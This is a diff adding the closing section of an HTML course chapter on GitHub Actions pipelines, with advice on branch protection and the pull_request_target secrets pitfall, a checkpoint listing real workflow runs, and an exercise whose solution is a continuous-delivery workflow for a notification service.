+<div class="callout senior"><p class="t">Senior's note</p><p>The best branch protection I've worked with had three required checks, not thirty: a fast "build and unit tests" gate per touched app (via a changes job), the E2E suite, and a review. Everything else was informative. Too many required checks and people start asking for admin overrides; a pipeline people route around protects nothing.</p></div>
+<div class="callout senior"><p class="t">Senior's note: protect the pipeline itself</p><p>Anyone who can edit <code>.github/workflows/</code> can change what CI checks, or make a workflow print secrets. Add a <code>CODEOWNERS</code> line like <code>/.github/workflows/ @your-org/platform</code> and turn on "require review from code owners", so pipeline changes always get a second pair of eyes from someone who knows what <code>pull_request_target</code> means.</p></div>
+<h3>Preview environments (an idea)</h3>
+<p>A preview environment is a short-lived deployment per pull request, so reviewers click the change instead of imagining it. For our React app the shape would be: on <code>pull_request</code>, build with the PR number baked in, upload to a bucket prefix (or a bucket per PR) created by the <code>frontend</code> Terraform module, post the URL as a PR comment, and on <code>pull_request: types: [closed]</code> delete it. GitHub's <code>environment:</code> key can carry a <code>url</code>, which shows up as a "View deployment" button on the PR.</p>
+<div class="callout warn"><p class="t">Gotcha: <code>pull_request_target</code> is not "pull_request with secrets"</p><p>Preview deployments need cloud credentials, and forked PRs don't get secrets. The tempting fix is <code>pull_request_target</code>, which runs in the context of the base branch <em>with</em> secrets. If that workflow then checks out and builds the PR's code, you've handed your secrets to any stranger who opens a PR: their <code>package.json</code> scripts run with your keys. Use previews for same-repo branches only, or split into an unprivileged build workflow and a privileged deploy workflow that only handles the built artifact.</p></div>
+
+<h2 id="checkpoint">Checkpoint: what has actually run</h2>
+<div class="checkpoint"><p class="t">Checkpoint: parse every workflow, then ask GitHub (real output)</p>
+<figure class="code"><figcaption>Terminal</figcaption>
+<pre><code class="language-bash">$ python3 - &lt;&lt;'EOF'
+import yaml, glob
+for f in sorted(glob.glob('.github/workflows/*.yml')):
+    d = yaml.safe_load(open(f))
+    on = d.get(True) or d.get('on')          # YAML 1.1: the key "on" parses as True
+    print(f"{f.split('/')[-1]:30} jobs={list(d['jobs'])} triggers={list(on)} permissions={d.get('permissions')}")
+EOF
+assistant-service-ci.yml       jobs=['build'] triggers=['pull_request', 'push'] permissions={'contents': 'read'}
+backend-cd.yml                 jobs=['deploy'] triggers=['workflow_dispatch', 'push'] permissions={'contents': 'read'}
+backend-ci.yml                 jobs=['build'] triggers=['pull_request'] permissions={'contents': 'read'}
+e2e.yml                        jobs=['e2e'] triggers=['pull_request', 'push', 'workflow_dispatch'] permissions={'contents': 'read'}
+frontend-angular-ci.yml        jobs=['build-and-test'] triggers=['push', 'pull_request', 'workflow_dispatch'] permissions={'contents': 'read'}
+frontend-react-cd.yml          jobs=['deploy'] triggers=['workflow_dispatch', 'push'] permissions={'contents': 'read'}
+frontend-react-ci.yml          jobs=['build-and-test', 'e2e'] triggers=['pull_request', 'workflow_dispatch'] permissions={'contents': 'read'}
+notification-service-ci.yml    jobs=['build'] triggers=['pull_request', 'push'] permissions={'contents': 'read'}
+rust-ci.yml                    jobs=['check'] triggers=['pull_request', 'push'] permissions=None
+
+$ grep -n "github.event" .github/workflows/*.yml
+.github/workflows/backend-cd.yml:32:          COMMIT_MESSAGE: ${{ github.event.head_commit.message }}
+.github/workflows/frontend-react-cd.yml:43:          COMMIT_MESSAGE: ${{ github.event.head_commit.message }}
+
+$ gh run list --limit 30
+completed  success  Upgrade to Spring Boot 4.2 / Java 25 and add the 2026 tutorial  Frontend Angular CI  upgrade/spring-boot-4-kafka  push  49229534060  47s  2026-12-14T06:45:17Z
+
+$ gh run view 49229534060
+✓ upgrade/spring-boot-4-kafka Frontend Angular CI · 49229534060
+JOBS
+✓ build-and-test in 43s (ID 151449939604)
+ANNOTATIONS
+! Node.js 20 is deprecated. The following actions target Node.js 20 but are being forced to run on Node.js 24: actions/checkout@v4, actions/setup-node@v4. ...
+-   6 passed (5.4s)</code></pre></figure>
+<p>So: all nine files parse; every one but <code>rust-ci.yml</code> declares least-privilege permissions; untrusted event data only ever appears in <code>env:</code>. And honestly: <strong>only one workflow has run on GitHub so far</strong>, Frontend Angular CI, green in 43 seconds with its 6 Playwright specs passing, because pushing the upgrade branch matched its any-branch <code>push</code> trigger. Every other workflow waits for a pull request into <code>main</code> or a push to <code>main</code>, and none has happened yet. The commands each workflow runs were all run locally (that's where every test count in this course comes from), but expect a first-run fix or two when the PR opens. First runs of new pipelines always need one.</p></div>
+<div class="callout shortcut"><p class="t">Shortcut</p><p>From the terminal: <code>gh run list</code>, <code>gh run watch</code> (live-follow the current run), <code>gh run view --log-failed</code> (only the failing step's log), <code>gh run download &lt;id&gt; -n e2e-evidence</code> (grab an artifact), and <code>gh workflow run e2e.yml --ref my-branch</code> for anything with <code>workflow_dispatch</code>.</p></div>
+
+<h2 id="mission">Mission</h2>
+<div class="mission"><p class="t">Continuous delivery for the notification service</p>
+<p>Write <code>.github/workflows/notification-service-cd.yml</code>: on push to <code>main</code> touching <code>notification-service/**</code> (or manual dispatch), run <code>verify</code>, build and push the image with Jib tagged with the commit SHA, and only then, after a human approves, "deploy". Requirements: least-privilege permissions, a deploy concurrency group that queues instead of cancelling, the build and the deploy as separate jobs, and no untrusted input in <code>run:</code>. Then create the <code>production</code> environment with a required reviewer in <em>Settings → Environments</em>.</p>
+<details><summary>Hint</summary><p>Jib's image name comes from pom properties: <code>docker.io/${docker.username}/${docker.image.name}:${docker.image.tag}</code>, so pass <code>-Ddocker.image.tag=…</code>. Pass the tag from the build job to the deploy job with job <code>outputs</code>. <code>environment: production</code> on the deploy job is what makes GitHub pause for approval, and environment secrets are only released after approval.</p></details>
+<details><summary>Solution</summary>
+<pre><code class="language-yaml">name: CD - Notification Service
+
+on:
+  workflow_dispatch:
+  push:
+    branches: [main]
+    paths:
+      - notification-service/**
+      - .github/workflows/notification-service-cd.yml
+
+permissions:
+  contents: read
+
+concurrency:
+  group: notification-service-deploy
+  cancel-in-progress: false        # queue deploys, never kill one halfway
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    outputs:
+      tag: ${{ steps.tag.outputs.tag }}
+    defaults:
+      run:
+        working-directory: ./notification-service
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with:
+          distribution: 'temurin'
+          java-version: '25'
+          cache: 'maven'
+      - name: Image tag
+        id: tag
+        run: echo "tag=${GITHUB_SHA::12}" &gt;&gt; "$GITHUB_OUTPUT"
+      - name: Login to Docker Hub
+        uses: docker/login-action@v3
+        with:
+          username: ${{ secrets.DOCKERHUB_USERNAME }}
+          password: ${{ secrets.DOCKERHUB_ACCESS_TOKEN }}
+      - name: Test, build and push the image
+        env:
+          TAG: ${{ steps.tag.outputs.tag }}
+        run: mvn -ntp -B verify jib:build -Ddocker.image.tag="$TAG"
+
+  deploy:
+    needs: build
+    runs-on: ubuntu-latest
+    environment:
+      name: production               # required reviewers: GitHub pauses here for approval
+    steps:
+      - name: Deploy
+        env:
+          TAG: ${{ needs.build.outputs.tag }}
+        run: |
+          echo "Deploying amigoscode/notification-service:$TAG"
+          # e.g. update the ECS service from Chapter 12 with the new image
+          # (aws ecs update-service ..., credentials via OIDC + id-token: write on this job)</code></pre>
+<p>What each requirement buys you: separate jobs mean the approval pauses <em>after</em> the image exists, so you approve a specific, tested artifact. The concurrency group without cancel queues a second merge behind the first deploy instead of killing it. The commit SHA as tag makes "what's running?" answerable from the image alone, no tag-bump commit needed. The step output goes through <code>env:</code> out of habit: it's our own value, but the habit is what protects you the day someone pipes in a branch name.</p></details></div>
+
+<h2 id="recap">Recap</h2>
+<div class="tiles">
+<div class="tile"><b>9</b><span>workflows, one per deployable + E2E</span></div>
+<div class="tile"><b>8 / 9</b><span>declare least privilege</span></div>
+<div class="tile"><b>2</b><span>injection-prone steps fixed</span></div>
+<div class="tile"><b>1</b><span>has run on GitHub (green)</span></div>
+</div>
+<p>You can now tell CI from continuous delivery from continuous deployment, and you know why our pipelines look the way they do: fail fast (Maven's lifecycle, step order, <code>needs</code>, a separate E2E workflow), run only what a change can affect (path filters, with their required-check trap), cache downloads but never results, keep evidence for failures, give the token only what a job needs, and never paste untrusted event data into shell. You walked the backend's CI and CD fully, every other workflow by its differences, and you have three suggestions ready to go: a Terraform CI job, a browser matrix and preview environments. The honest status: the workflows are complete and their commands verified locally, but only the Angular one has run on GitHub so far.</p>
+<p>Next, <a href="25-link-it-all.html">Chapter 25</a> puts everything together: one Terraform apply on LocalStack, one compose up with observability, and one sign-up traced through every component you've built.</p>
+
+</article>
+</div>
+<script src="assets/course.js"></script>
+</body>
+</html>
